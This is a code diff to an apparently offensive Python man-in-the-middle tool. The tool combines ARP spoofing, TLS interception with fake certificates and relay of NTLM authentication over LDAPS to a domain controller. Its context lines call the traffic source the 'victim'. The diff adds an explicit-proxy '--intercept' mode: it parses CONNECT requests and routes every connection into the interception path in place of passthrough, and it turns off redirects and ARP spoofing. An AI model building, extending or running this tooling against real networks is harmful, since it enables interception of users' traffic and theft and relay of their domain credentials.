@@ -235,8 +235,36 @@ class ProxyConn(threading.Thread):
         self._ldap_up = None      # LDAPS socket to the DC (NTLM shuttle, lifetime = HTTP conn)
         self._ldap_buf = b""      # leftover LDAP framing between Type1 and Type3
 
+    explicit_proxy = False    # --intercept: clients send CONNECT, destination comes from it
+
     def _orig_dst(self):
+        if self.explicit_proxy:
+            return self._read_connect()
         return original_dst(self.client)
+
+    def _read_connect(self):
+        """Explicit proxy: read the client's `CONNECT host:port`, answer 200, return (host, port).
+
+        The client sends its ClientHello only after the 200, so nothing else is buffered."""
+        buf = b""
+        while b"\r\n\r\n" not in buf:
+            chunk = self.client.recv(4096)
+            if not chunk or len(buf) > 65536:
+                raise OSError("no CONNECT request")
+            buf += chunk
+        request_line = buf.split(b"\r\n", 1)[0].decode("latin1").split()
+        if len(request_line) < 2 or request_line[0].upper() != "CONNECT":
+            self.client.sendall(b"HTTP/1.1 405 Method Not Allowed\r\nConnection: close\r\n\r\n")
+            raise OSError("not a CONNECT request")
+        target = request_line[1]
+        if ":" in target and not target.endswith("]"):
+            host, _, port = target.rpartition(":")
+            port = int(port) if port.isdigit() else 443
+        else:
+            host, port = target, 443
+        host = host.strip("[]")
+        self.client.sendall(b"HTTP/1.1 200 Connection established\r\n\r\n")
+        return host, port
 
     def _passthrough(self, peer, ip, port, sni):
         """Transparent TCP relay: we do NOT terminate TLS (stays end-to-end).
@@ -284,7 +312,7 @@ class ProxyConn(threading.Thread):
         # end-to-end victim<->real server (no fake cert -> no "bad certificate" on the
         # Zoom/external side even if its IP falls within --only-ips).
         sni = _peek_sni(self.client)
-        if not (sni and self.certstore.is_internal(sni)):
+        if not self.explicit_proxy and not (sni and self.certstore.is_internal(sni)):
             return self._passthrough(peer, real_ip, real_port, sni)
 
         try:
@@ -676,9 +704,14 @@ def run(args):
                 if args.only_ips else None)
     shutdown = Shutdown()
     spoofer = None
-    enable_redirects(args, shutdown, ports, args.proxy_port, only_ips)
+    ProxyConn.explicit_proxy = args.intercept
+    if args.intercept:
+        log.info("[INTERCEPT] explicit proxy on :%d - clients CONNECT to this host; "
+                 "no REDIRECT, no ARP", args.proxy_port)
+    else:
+        enable_redirects(args, shutdown, ports, args.proxy_port, only_ips)
     start_capture(args, shutdown, ports)
-    if not (args.no_arp or args.no_spoofing):
+    if not (args.no_arp or args.no_spoofing or args.intercept):
         spoofer = ARPSpoofer(targets, args.gateway, args.interface,
                              extra_peers=[i for i in only_ips or [] if not is_ipv6(i)])
         spoofer.start()
